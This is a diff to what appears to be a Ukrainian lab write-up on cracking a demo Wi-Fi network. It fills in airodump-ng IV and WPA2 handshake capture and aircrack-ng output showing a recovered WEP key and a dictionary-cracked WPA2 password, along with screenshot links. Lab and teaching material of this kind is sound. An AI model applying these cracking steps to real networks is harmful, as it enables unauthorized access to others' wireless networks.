@@ -92,6 +92,8 @@ screen airodump-ng mon0
 | SSID | `demowifi` |
 | BSSID | `02:00:00:00:0A:00` |
 
+![airodump-ng: виявлена WEP-мережа demowifi на каналі 1](wifi/01_wep_airodump.png)
+
 ### Крок 2. Збір IV
 
 Перехоплюємо пакети лише цільової мережі на її каналі й пишемо у файл `demo`:
@@ -115,13 +117,16 @@ aircrack-ng на основі зібраних IV відновлює WEP-клю�
 ```
                            Aircrack-ng 1.7
 
-      [00:00:00] Tested ... keys (got NNNN IVs)
+      [00:00:01] Tested 446881 keys (got 3932 IVs)
 
-                         KEY FOUND! [ XX:XX:XX:XX:XX ]
+                 KEY FOUND! [ 31:32:33:34:35 ] (ASCII: 12345 )
       Decrypted correctly: 100%
 ```
 
-**Результат:** пароль мережі `demowifi` (WEP) відновлено.
+![aircrack-ng: KEY FOUND для WEP — ASCII 12345](wifi/02_wep_key_found.png)
+
+**Результат:** пароль мережі `demowifi` (WEP) відновлено — `12345`
+(ключ `31:32:33:34:35`).
 
 ---
 
@@ -152,7 +157,10 @@ screen airodump-ng -w demo --bssid 02:00:00:00:02:00 sta0-wlan0
 ```
 
 Коли handshake зловлено, у верхньому правому куті `airodump-ng` з'являється позначка
-`WPA handshake: 02:00:00:00:02:00`. Зупиняємо захоплення через `CTRL-C`.
+`WPA handshake: 02:00:00:00:02:00`, а в рядку станції — позначка `EAPOL`. Зупиняємо
+захоплення через `CTRL-C`.
+
+![airodump-ng: перехоплено WPA handshake (EAPOL) для demowifi](wifi/03_wpa2_handshake.png)
 
 ### Крок 2. Перебір за словником
 
@@ -169,16 +177,18 @@ aircrack-ng перебирає кандидатів і знаходить збі
 ```
                            Aircrack-ng 1.7
 
-      [00:00:00] N/M keys tested ...
+      [00:00:01] 700/106868 keys tested (572.46 k/s)
 
-                         KEY FOUND! [ <password> ]
+      KEY FOUND! [ 123456789a ]
 
-      Master Key     : ...
-      Transient Key  : ...
-      EAPOL HMAC     : ...
+      Master Key     : 9A 05 55 FF 3B 59 B1 79 A4 68 4A 44 8F 77 3E 5B ...
+      Transient Key  : F8 27 7F E0 F6 3F 8E 88 CC FA 67 34 DB 4E 03 E2 ...
+      EAPOL HMAC     : F7 50 37 D5 56 9C 43 D2 3F AA D4 EB 63 1B FC 1A
 ```
 
-**Результат:** пароль мережі `demowifi` (WPA2) знайдено у словнику.
+![aircrack-ng: KEY FOUND для WPA2 — 123456789a](wifi/04_wpa2_key_found.png)
+
+**Результат:** пароль мережі `demowifi` (WPA2) знайдено у словнику — `123456789a`.
 
 ---
 
